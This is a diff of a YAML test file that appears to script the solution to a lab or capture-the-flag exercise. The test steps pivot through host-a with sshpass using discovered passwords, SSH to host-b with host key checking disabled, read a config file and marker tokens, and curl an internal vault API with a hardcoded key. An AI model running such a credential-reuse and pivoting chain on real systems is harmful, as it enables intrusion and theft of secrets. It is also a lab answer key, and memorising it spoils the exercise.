@@ -176,15 +176,15 @@ test:
       expect: "thr33"
       timeout: 15
 
-    - name: "SSH to host-b with discovered credentials"
-      command: "sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'whoami' 2>&1"
+    - name: "Pivot through host-a to SSH to host-b with discovered credentials"
+      command: "sshpass -p '{cred.teller.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.teller.user}@{target.host-a} \"sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'whoami'\" 2>&1"
       expect: "appuser"
-      timeout: 15
+      timeout: 25
 
     - name: "Read API config from host-b and get token 2"
-      command: "sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'cat /opt/meridian/services/api-gateway/config.yml 2>/dev/null && echo --- && cat /home/appuser/marker.txt' 2>&1"
+      command: "sshpass -p '{cred.teller.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.teller.user}@{target.host-a} \"sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'cat /opt/meridian/services/api-gateway/config.yml 2>/dev/null && echo --- && cat /home/appuser/marker.txt'\" 2>&1"
       expect: "h0p"
-      timeout: 15
+      timeout: 25
 
     - name: "Curl host-c API with discovered API key to get token 3"
       command: "sshpass -p '{cred.appuser.pass}' ssh -o StrictHostKeyChecking=no -o UserKnownHostsFile=/dev/null {cred.appuser.user}@{target.host-b} 'curl -s -H \"X-API-Key: MTB_k3y_h0p_l4t3r4l\" http://meridian-core:8080/api/vault' 2>&1"
